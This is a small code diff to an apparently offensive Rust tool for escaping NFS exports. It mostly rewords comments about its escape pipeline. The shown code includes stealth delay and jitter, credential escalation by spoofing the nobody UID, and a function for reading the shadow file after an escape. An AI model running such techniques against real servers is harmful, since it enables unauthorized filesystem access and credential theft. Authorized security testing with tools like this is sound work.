@@ -9,7 +9,7 @@
 //! Phase 6 reports the results to the operator.
 //!
 //! Two modes:
-//!   - **Full** (default, `escape <HOST>`): discovers all exports, uses all 15 handle
+//!   - **Full** (default, `escape <HOST>`): discovers all exports, uses all 16 handle
 //!     sources, brute-force scan, multi-version probing.
 //!   - **Fast** (`--fast`, requires `HOST:/export`): one export, one version, no
 //!     brute-force, ~10-80 RPCs.
@@ -240,8 +240,7 @@ pub(crate) async fn run(args: EscapeArgs, globals: &GlobalOpts) -> anyhow::Resul
 /// Run the escape pipeline in fast mode for a single host:export.
 ///
 /// Returns the best `AnnotatedTreeTop`, if any escape succeeded. Called by
-/// `shell escape-root` and `scan --auto-escape` instead of the old
-/// `find_escape_any()`.
+/// `shell escape-root` and `scan --auto-escape`.
 pub(crate) async fn run_fast(host: &str, export: &str, globals: &GlobalOpts) -> anyhow::Result<Option<AnnotatedTreeTop>> {
     let addr = parse_addr_with_port(host, globals.nfs_port)?;
     let stealth = StealthConfig::new(globals.delay, globals.jitter);
@@ -958,7 +957,7 @@ async fn probe_and_confirm_v3(client: &Nfs3Client, candidate: &EscapeCandidate, 
             None
         },
         Err(ref e) if e.is_permission_denied() => {
-            // Credential escalation: try nobody first, then the ladder
+            // Credential escalation: read the owner as nobody, then walk the ladder
             let cred_nobody = Credential::Sys(AuthSys::with_groups(65534, 65534, &[65534], client.machinename()));
             let nobody_client = client.with_credential(cred_nobody, 65534, 65534);
 
@@ -1213,7 +1212,7 @@ async fn probe_access_rank(tt: &VerifiedTreeTop, addr: SocketAddr, export: &str,
         };
     }
 
-    // Fallback: v4 squash probe (no ACCESS procedure equivalent, read-only test)
+    // Fallback: v4 squash probe (read test only; the write check uses NFSv3 ACCESS)
     if tt.v4_confirmed {
         let v4 = make_v4_pooled_client(addr, export, stealth.clone(), nfs_port, globals);
         stealth.wait().await;
@@ -1540,7 +1539,7 @@ async fn try_read_shadow_post_escape(client: &Nfs3Client, root_fh: &FileHandle) 
 
 /// Acquire a seed handle via NFSv4 LOOKUP into the export path.
 ///
-/// Connects to port 2049, navigates PUTROOTFH -> LOOKUP chain to the export
+/// Connects to the NFS port (2049 unless `--nfs-port`), navigates PUTROOTFH -> LOOKUP chain to the export
 /// path components, then GETFH to retrieve the file handle. This handle has
 /// the correct fsid for the export's filesystem and can serve as an escape
 /// seed even when MOUNT is firewalled.
